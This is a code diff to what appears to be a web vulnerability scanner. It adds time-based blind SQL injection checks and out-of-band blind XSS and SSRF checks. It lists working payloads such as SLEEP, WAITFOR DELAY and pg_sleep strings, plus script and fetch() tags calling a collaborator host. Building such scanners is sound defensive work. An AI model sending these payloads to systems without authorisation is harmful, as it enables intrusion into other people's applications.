@@ -77,6 +77,14 @@ public final class ActiveChecks {
             "Microsoft OLE DB Provider", "ODBC SQL Server Driver",
             "quoted string not properly terminated", "mysql_fetch"
         };
+        private static final String[][] TIME_PAYLOADS = {
+            {"' OR SLEEP(5)-- ", "mysql"},
+            {"'; WAITFOR DELAY '0:0:5'-- ", "mssql"},
+            {"' OR pg_sleep(5)-- ", "postgres"},
+            {"' || (SELECT CASE WHEN (1=1) THEN randomblob(100000000) ELSE 1 END)-- ", "sqlite"},
+            {"1; SELECT CASE WHEN (1=1) THEN pg_sleep(5) ELSE pg_sleep(0) END-- ", "postgres"},
+        };
+        private static final long TIME_THRESHOLD_MS = 4000;
 
         @Override
         public List<ScanIssue> check(HttpRequest baseReq, HttpResponse baseResp, String url,
@@ -89,13 +97,33 @@ public final class ActiveChecks {
                 String body = bodyStr(resp);
                 for (String err : SQL_ERRORS) {
                     if (body.toLowerCase().contains(err.toLowerCase()) && !baseBody.toLowerCase().contains(err.toLowerCase())) {
-                        return List.of(issue("SQL injection",
+                        return List.of(issue("SQL injection (error-based)",
                                 "Parameter '" + point.name() + "' triggers a database error. "
                                 + "Payload: " + payload + ", Error indicator: " + err,
                                 Severity.HIGH, Confidence.FIRM, url,
                                 "Use parameterised queries and prepared statements.",
                                 "sql-injection"));
                     }
+                }
+            }
+            // Time-based blind detection
+            long baselineStart = System.currentTimeMillis();
+            sender.send(point.buildRequest(point.baseValue()));
+            long baselineMs = System.currentTimeMillis() - baselineStart;
+
+            for (String[] pair : TIME_PAYLOADS) {
+                HttpRequest attack = point.buildRequest(pair[0]);
+                long start = System.currentTimeMillis();
+                HttpResponse resp = sender.send(attack);
+                long elapsed = System.currentTimeMillis() - start;
+                if (resp != null && elapsed > TIME_THRESHOLD_MS && elapsed > baselineMs * 3) {
+                    return List.of(issue("SQL injection (time-based blind)",
+                            "Parameter '" + point.name() + "' responds with a significant delay when injected with a time-delay payload. "
+                            + "Payload: " + pair[0].trim() + " (target DB: " + pair[1] + "), "
+                            + "Response time: " + elapsed + "ms vs baseline " + baselineMs + "ms.",
+                            Severity.HIGH, Confidence.TENTATIVE, url,
+                            "Use parameterised queries and prepared statements.",
+                            "sql-injection-blind"));
                 }
             }
             return List.of();
@@ -263,6 +291,83 @@ public final class ActiveChecks {
                         Severity.HIGH, Confidence.CERTAIN, url,
                         "Disable external entity processing in the XML parser.",
                         "xxe"));
+            }
+            return List.of();
+        }
+    }
+
+    /** Blind XSS via Collaborator out-of-band interaction. */
+    static final class BlindXss implements ActiveCheck {
+        private final dev.sluice.app.collab.CollaboratorServer collaborator;
+
+        BlindXss(dev.sluice.app.collab.CollaboratorServer collaborator) {
+            this.collaborator = collaborator;
+        }
+
+        @Override
+        public List<ScanIssue> check(HttpRequest baseReq, HttpResponse baseResp, String url,
+                                      RequestInsertionPoint point, Scanner.RequestSender sender) {
+            if (collaborator == null) return List.of();
+            String collabPayload = collaborator.generatePayload();
+            String idPrefix = collabPayload.substring(0, collabPayload.indexOf('.'));
+            String[] xssPayloads = {
+                "<script src=http://" + collabPayload + "/x></script>",
+                "\"><img src=http://" + collabPayload + "/i>",
+                "'><img src=http://" + collabPayload + "/i>",
+                "<input onfocus=fetch('http://" + collabPayload + "/f') autofocus>",
+            };
+            for (String payload : xssPayloads) {
+                HttpRequest attack = point.buildRequest(payload);
+                sender.send(attack);
+            }
+            try { Thread.sleep(3000); } catch (InterruptedException ignored) { Thread.currentThread().interrupt(); }
+            var hits = collaborator.pollInteractions(idPrefix);
+            if (!hits.isEmpty()) {
+                return List.of(issue("Blind XSS (out-of-band)",
+                        "Parameter '" + point.name() + "' triggered an out-of-band interaction via Collaborator (" + collabPayload + "). "
+                        + "Interaction type: " + hits.get(0).type() + " from " + hits.get(0).clientIp() + ". "
+                        + "This indicates stored/blind XSS where the payload is rendered in a different context.",
+                        Severity.HIGH, Confidence.FIRM, url,
+                        "HTML-encode all stored user input. Use Content-Security-Policy to restrict script sources.",
+                        "blind-xss"));
+            }
+            return List.of();
+        }
+    }
+
+    /** Blind SSRF via Collaborator out-of-band interaction. */
+    static final class BlindSsrf implements ActiveCheck {
+        private final dev.sluice.app.collab.CollaboratorServer collaborator;
+
+        BlindSsrf(dev.sluice.app.collab.CollaboratorServer collaborator) {
+            this.collaborator = collaborator;
+        }
+
+        @Override
+        public List<ScanIssue> check(HttpRequest baseReq, HttpResponse baseResp, String url,
+                                      RequestInsertionPoint point, Scanner.RequestSender sender) {
+            if (collaborator == null) return List.of();
+            String collabPayload = collaborator.generatePayload();
+            String idPrefix = collabPayload.substring(0, collabPayload.indexOf('.'));
+            String[] ssrfPayloads = {
+                "http://" + collabPayload,
+                "https://" + collabPayload,
+                "http://" + collabPayload + "/api",
+            };
+            for (String payload : ssrfPayloads) {
+                HttpRequest attack = point.buildRequest(payload);
+                sender.send(attack);
+            }
+            try { Thread.sleep(3000); } catch (InterruptedException ignored) { Thread.currentThread().interrupt(); }
+            var hits = collaborator.pollInteractions(idPrefix);
+            if (!hits.isEmpty()) {
+                return List.of(issue("Blind SSRF (out-of-band)",
+                        "Parameter '" + point.name() + "' triggered an out-of-band interaction via Collaborator (" + collabPayload + "). "
+                        + "Interaction type: " + hits.get(0).type() + " from " + hits.get(0).clientIp() + ". "
+                        + "The server made an HTTP/DNS request to an attacker-controlled domain.",
+                        Severity.HIGH, Confidence.FIRM, url,
+                        "Validate and restrict URLs to an allowlist. Block requests to internal and attacker-controlled domains.",
+                        "blind-ssrf"));
             }
             return List.of();
         }
